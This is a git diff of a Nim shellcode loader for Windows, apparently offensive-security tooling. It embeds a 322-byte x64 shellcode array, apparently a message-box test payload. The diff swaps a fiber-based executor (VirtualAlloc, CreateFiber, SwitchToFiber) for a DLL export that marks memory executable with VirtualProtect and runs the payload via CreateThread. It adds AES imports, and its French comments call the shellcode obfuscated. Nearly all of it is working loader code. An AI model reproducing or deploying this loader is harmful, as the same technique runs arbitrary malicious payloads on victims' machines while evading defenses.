@@ -2,6 +2,9 @@
 import winim
 import times
 import os
+import nimcrypto
+import nimcrypto/[rijndael, bcmode]
+
     
 var shellcode: array[322, byte] = [
     byte 0xfc,0x48,0x81,0xe4,0xf0,0xff,
@@ -33,49 +36,48 @@ var shellcode: array[322, byte] = [
 0x65,0x42,0x6f,0x78,0x00,0x75,0x73,0x65,0x72,0x33,0x32,0x2e,
 0x64,0x6c,0x6c,0x00]
 
-proc fiberTrampoline(param: pointer) {.stdcall.} =
-  let sc = cast[proc () {.cdecl.}](param)
-  sc()
+proc NimMain() {.cdecl, importc.}
 
+proc Test(){.stdcall, exportc, dynlib.}=
+  let processId = GetCurrentProcessId()
+  echo "Current process ID: ", processId
 
-proc fiber_execute_shellcode() =
-  let mem = VirtualAlloc(nil, shellcode.len, MEM_COMMIT, PAGE_EXECUTE_READWRITE)
-  let MasterFiber = ConvertThreadToFiber(NULL)
-  let vAlloc = VirtualAlloc(NULL, cast[SIZE_T](shellcode.len), MEM_COMMIT, PAGE_EXECUTE_READ_WRITE)
-  var bytesWritten: SIZE_T
-  let pHandle = GetCurrentProcess()
-  WriteProcessMemory( pHandle, vAlloc, unsafeaddr shellcode, cast[SIZE_T](shellcode.len), addr bytesWritten)
-  let xFiber = CreateFiber(0, cast[LPFIBER_START_ROUTINE](vAlloc), NULL)
-  SwitchToFiber(xFiber)
+  # Allouer mémoire
+  var allocated: LPVOID = VirtualAlloc(nil, shellcode.len, MEM_COMMIT, PAGE_READWRITE)
+  # Copier le shellcode obfusqué
+  copyMem(allocated, unsafeAddr shellcode[0], shellcode.len)
 
+  var oldProtect: DWORD
 
-  if mem == nil:
-    echo "no allocated memory"
+  discard VirtualProtect(allocated , cast[SIZE_T](shellcode.len), 
+                          PAGE_EXECUTE_READ, addr oldProtect)
+
+  var threadId: DWORD
+  let thread = CreateThread(
+    nil,
+    0,
+    cast[LPTHREAD_START_ROUTINE](allocated),
+    nil,
+    0,
+    addr threadId
+  )
+
+  if thread == 0:
+    echo "Thread creation failed"
+    discard VirtualFree(allocated, 0, MEM_RELEASE)
     return
 
-  copyMem(mem, shellcode[0].addr, shellcode.len)
+  echo "Thread created with ID: ", threadId
+  discard WaitForSingleObject(thread, INFINITE)
+  discard CloseHandle(thread)
+
+  # Nettoyer
+  discard VirtualFree(allocated, 0, MEM_RELEASE)
 
 
-  let memFiber = ConvertThreadToFiber(nil)
-  if memFiber == nil:
-    echo "error when converting thread to fiber"
-    discard VirtualFree(mem, 0, MEM_RELEASE)
-    return
+  proc DllMain(hinstDLL: HINSTANCE, fdwReason: DWORD, lpvReserved: LPVOID): BOOL {.stdcall, exportc, dynlib.} =
+  if fdwReason == DLL_PROCESS_ATTACH:
+    NimMain()
 
-
-  let newFiber = CreateFiber(0, cast[LPFIBER_START_ROUTINE](fiberTrampoline), mem)
-  if newFiber == nil:
-    echo "error when creating fiber"
-    discard ConvertFiberToThread()
-    discard VirtualFree(mem, 0, MEM_RELEASE)
-    return
-
-  SwitchToFiber(newFiber)
-
- 
-
-proc Main() =
-  fiber_execute_shellcode()
-
-when isMainModule:
-  Main()
+  return true
+  
